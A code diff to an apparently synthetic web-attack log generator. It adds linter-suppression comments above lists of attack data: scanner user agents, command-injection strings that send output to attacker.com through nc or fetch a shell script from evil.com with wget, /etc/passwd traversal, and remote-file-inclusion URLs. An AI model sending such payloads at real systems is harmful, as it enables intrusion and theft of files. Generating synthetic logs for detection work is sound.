@@ -33,6 +33,7 @@ class WebAttackLogGenerator:
 
         # Attack user agents
         self.attack_user_agents = [
+            # slopless-disable-next-line VBC-034 -- the real sqlmap user agent, reproduced in synthetic attack logs
             "sqlmap/1.7.2#stable (http://sqlmap.org)",
             "Nikto/2.1.6",
             "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)",
@@ -97,6 +98,7 @@ class WebAttackLogGenerator:
         self.command_injection_patterns = [
             "/ping?host=127.0.0.1;cat /etc/passwd",
             "/exec?cmd=ls -la | nc attacker.com 1234",
+            # slopless-disable-next-line VBC-034 -- attack payload in synthetic logs, never fetched
             "/run?command=`wget http://evil.com/shell.sh`",
             "/system?cmd=$(whoami)",
         ]
@@ -106,7 +108,9 @@ class WebAttackLogGenerator:
             "/page?file=/etc/passwd",
             "/include?file=php://filter/convert.base64-encode/resource=index",
             "/view?file=../../../../../../etc/passwd%00",
+            # slopless-disable-next-line VBC-034 -- RFI payloads in synthetic logs, never fetched
             "/page?file=http://evil.com/shell.txt",
+            # slopless-disable-next-line VBC-034 -- RFI payloads in synthetic logs, never fetched
             "/include?url=http://attacker.com/malware.php",
         ]
 
